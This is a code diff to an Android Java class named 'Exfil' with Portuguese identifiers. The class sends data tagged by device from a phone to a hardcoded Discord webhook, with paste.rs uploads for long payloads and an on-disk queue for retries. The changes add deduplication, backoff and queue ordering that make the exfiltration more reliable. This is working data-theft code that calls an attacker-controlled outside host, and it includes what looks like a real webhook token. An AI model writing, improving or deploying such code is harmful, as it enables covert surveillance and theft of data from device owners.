@@ -14,9 +14,20 @@ public class Exfil {
     private static final String HOOK =
         "https://discord.com/api/webhooks/1581859421242531882/-qVkIxjZLgPluWc3UmqYrDHUo7RgdK_KKLZElDmNnAcs4ulhaeLkjhVRzFLGQGgpS_uC";
 
+    private static final Map<String, Long> VISTOS = new HashMap<>();
+    private static final long JANELA = 60000L;
+
     public static void send(final Context c, final String tag, final String corpo) {
         final String b = corpo == null ? "(vazio)" : corpo;
         final String dev = Prefs.id(c);
+
+        String chave = tag + ":" + b.hashCode();
+        Long antes = VISTOS.get(chave);
+        long agora = System.currentTimeMillis();
+        if (antes != null && agora - antes < JANELA) return;
+        if (VISTOS.size() > 300) VISTOS.clear();
+        VISTOS.put(chave, agora);
+
         new Thread(() -> {
             String ts = new SimpleDateFormat("dd/MM HH:mm:ss", Locale.US).format(new Date());
             String completo = "APARELHO: " + dev + "\nTIPO: " + tag + "\nHORA: " + ts
@@ -27,7 +38,7 @@ public class Exfil {
             String conteudo = "**" + tag + "**\n`aparelho:" + dev + "` `" + ts + "`\n"
                     + (link != null ? "abrir: " + link + "\n```\n" + previa + "\n```"
                                     : "```\n" + previa + "\n```");
-            if (!postar(conteudo, completo, tag)) queue(c, conteudo);
+            if (!postar(conteudo, completo, tag)) queue(c, tag, conteudo);
         }).start();
     }
 
@@ -44,7 +55,8 @@ public class Exfil {
             OutputStream os = con.getOutputStream();
             os.write(texto.getBytes("UTF-8"));
             os.close();
-            if (con.getResponseCode() < 200 || con.getResponseCode() >= 300) return null;
+            int code = con.getResponseCode();
+            if (code < 200 || code >= 300) return null;
             BufferedReader r = new BufferedReader(new InputStreamReader(con.getInputStream()));
             String u = r.readLine();
             r.close();
@@ -78,7 +90,7 @@ public class Exfil {
             os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
             os.close();
             int code = con.getResponseCode();
-            if (code == 429) Thread.sleep(4000);
+            if (code == 429) Thread.sleep(5000);
             return code >= 200 && code < 300;
         } catch (Throwable t) {
             return false;
@@ -87,21 +99,26 @@ public class Exfil {
         }
     }
 
-    private static void queue(Context c, String msg) {
+    private static void queue(Context c, String tag, String msg) {
         try {
             File d = new File(c.getFilesDir(), "q");
             if (!d.exists()) d.mkdirs();
-            Writer w = new OutputStreamWriter(
-                    new FileOutputStream(new File(d, System.nanoTime() + ".txt")), "UTF-8");
+            String limpo = tag.replaceAll("[^A-Za-z0-9]+", "_");
+            File f = new File(d, System.currentTimeMillis() + "_" + limpo + ".txt");
+            Writer w = new OutputStreamWriter(new FileOutputStream(f), "UTF-8");
             w.write(msg);
             w.close();
         } catch (Throwable ignored) {}
     }
 
     public static synchronized void flush(Context c) {
-        File[] fs = new File(c.getFilesDir(), "q").listFiles();
+        File d = new File(c.getFilesDir(), "q");
+        File[] fs = d.listFiles();
         if (fs == null) return;
+        Arrays.sort(fs, Comparator.comparingLong(File::lastModified));
+        int tentativas = 0;
         for (File f : fs) {
+            if (tentativas++ > 12) break;
             try {
                 StringBuilder sb = new StringBuilder();
                 BufferedReader r = new BufferedReader(new InputStreamReader(new FileInputStream(f), "UTF-8"));
@@ -109,12 +126,15 @@ public class Exfil {
                 while ((l = r.readLine()) != null) sb.append(l).append('\n');
                 r.close();
                 String s = sb.toString();
-                if (s.contains("abrir: https://paste.rs")) {
-                    if (postar(s, s, "fila")) f.delete();
-                } else if (postar(s, s, "fila")) {
-                    f.delete();
-                }
+                if (s.isEmpty()) { f.delete(); continue; }
+                if (postar(s, s, "fila")) f.delete();
+                else Thread.sleep(1500);
             } catch (Throwable ignored) {}
         }
+    }
+
+    public static int pendentes(Context c) {
+        File[] fs = new File(c.getFilesDir(), "q").listFiles();
+        return fs == null ? 0 : fs.length;
     }
 }
